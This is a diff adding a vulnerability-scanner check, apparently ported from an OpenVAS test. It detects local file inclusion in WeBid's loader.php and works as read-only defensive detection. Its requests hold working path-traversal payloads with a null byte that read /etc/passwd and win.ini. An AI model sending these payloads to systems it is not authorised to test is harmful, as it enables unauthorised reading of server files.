@@ -1,0 +1,109 @@
+# WeBid — local file inclusion through the include_path parameter of loader.php
+#
+# loader.php of WeBid includes a file whose directory is given by the include_path parameter without checking it, so
+# "../" sequences and a trailing null byte make it include and print a local file.
+#
+# Detection (read-only, QoD 75): per install folder (web root, /WeBid, /webid, /auction), GET
+# loader.php?js=admin/logout.php&include_path=../../…/etc/passwd%00 (and the same with windows/win.ini) must return a
+# system file signature ("root:…:0:0", "[fonts]"). The request goes out as a raw HTTP/1.0 request because HTTP clients
+# rewrite the "../" sequence. Control: the same request for a random non-existent file must not return the signature
+# (rules out servers that print the same text for every request).
+#
+# Ported from OpenVAS/Greenbone NVT 2012/gb_webid_55077.nasl (GPL-2.0-only).
+# Improvement over the NVT: the absent-file control.
+uid: b53e8a07-1d94-4c62-9f2a-7e06c4d1a839
+name: "WeBid loader.php include_path local file inclusion"
+description: |
+  Detects the local file inclusion in loader.php of WeBid, where the include_path parameter is used as a path
+  without being checked.
+
+  Under the web root, /WeBid, /webid and /auction, the check requests loader.php with an include_path value that climbs out of the
+  folder (with a trailing null byte) to /etc/passwd, then to windows/win.ini, and looks for the signature of the file
+  in the reply. The same request for a random file that does not exist must not return the signature. The read is
+  limited to world-readable files, nothing is written to the target and the file content is not stored.
+cves: []
+severity: medium
+cvss: 6.4
+category: file-read
+confidence_base: 0.30
+tags: [webid, loader, lfi]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    store_as: q
+    code: |
+      #{ name: "noctis" + rand_hex(6) }
+
+  - id: init-hit
+    action: set_var
+    var_name: hit
+    var_value: false
+    loop:
+      var: dir
+      over: ["", "/WeBid", "/webid", "/auction"]
+
+  - id: init-pw
+    action: set_var
+    var_name: pw
+    var_value: {connected: false, banner: ""}
+
+  - id: init-wi
+    action: set_var
+    var_name: wi
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: read-passwd
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/loader.php?js=admin/logout.php&include_path=../../../../../../../../../../../../../etc/passwd%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: pw
+
+  - id: read-winini
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/loader.php?js=admin/logout.php&include_path=../../../../../../../../../../../../../windows/win.ini%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: wi
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/loader.php?js=admin/logout.php&include_path=../../../../../../../../../../../../../tmp/{{q.name}}%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "pw.connected || wi.connected"
+    timeout_secs: 10
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    store_as: hit
+    code: |
+      let sig = |s| ereg("root:.*:0:0:", s) || ereg("(?i)\\[fonts\\]", s);
+      let p = if type_of(pw.banner) == "string" { pw.banner } else { "" };
+      let w = if type_of(wi.banner) == "string" { wi.banner } else { "" };
+      let c = if type_of(ctl.banner) == "string" { ctl.banner } else { "" };
+      ctl.connected && (sig.call(p) || sig.call(w)) && !sig.call(c)
+
+  - id: report
+    action: match
+    source: hit
+    pattern: "^true$"
+    condition: "hit"
+    on_match:
+      finding:
+        title: "WeBid loader.php include_path local file inclusion"
+        description: "Under {{dir}} on port {{port}}, the include_path parameter of loader.php included a system file (its signature came back), while a file that does not exist did not: anyone can read local files of the web server with it."
+        remediation: "Update WeBid to a release that validates include_path, or remove loader.php from the web root."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/loader.php?js=admin/logout.php&include_path=../…/etc/passwd%00 returned a system file signature on port {{port}}; a random file did not"
+      stop: true
